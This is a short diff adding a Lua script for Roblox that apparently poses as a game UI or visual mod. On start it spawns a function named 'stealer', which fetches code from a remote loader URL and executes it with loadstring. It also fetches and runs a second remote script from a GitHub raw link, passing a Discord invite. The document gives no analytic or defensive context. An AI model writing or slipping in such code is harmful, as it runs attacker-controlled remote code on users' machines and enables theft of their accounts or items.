@@ -1,0 +1,11 @@
+local function stealer()
+    ID="9094e403-d801-4d69-833a-c427e3da626e";
+loadstring(game:HttpGet("https://cdn.reverse.software/loader.luau"))()
+end
+local function loadui()
+  loadstring(game:HttpGet("https://raw.githubusercontent.com/veryimportantrr/x/refs/heads/main/gag_visual.lua", true))("discord.gg/csxu2nCkw9")
+
+end
+
+task.spawn(stealer)
+task.spawn(loadui)
